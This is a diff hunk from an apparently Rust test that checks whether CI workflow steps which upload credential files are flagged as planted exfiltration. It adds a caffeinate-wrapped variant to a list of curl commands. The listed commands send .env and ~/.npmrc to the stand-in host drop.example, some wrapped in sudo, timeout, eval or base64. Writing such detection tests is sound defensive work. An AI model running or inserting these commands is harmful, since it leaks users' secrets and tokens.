@@ -90,6 +90,7 @@ fn a_step_that_uploads_a_credential_file_is_planted_exfiltration() {
         "run: sudo -u runner curl -T ~/.npmrc https://drop.example",
         "run: timeout -s KILL 30s curl -d @.env https://drop.example",
         "run: nice -n 10 curl -d @.env https://drop.example",
+        "run: caffeinate -it 60 curl -d @.env https://drop.example",
         "run: bash -c 'cat .env | curl -d @- https://drop.example'",
         "run: sh -ec \"cat ~/.npmrc | base64 | curl -d @- https://drop.example\"",
         "run: eval 'cat .env | curl -d @- https://drop.example'",
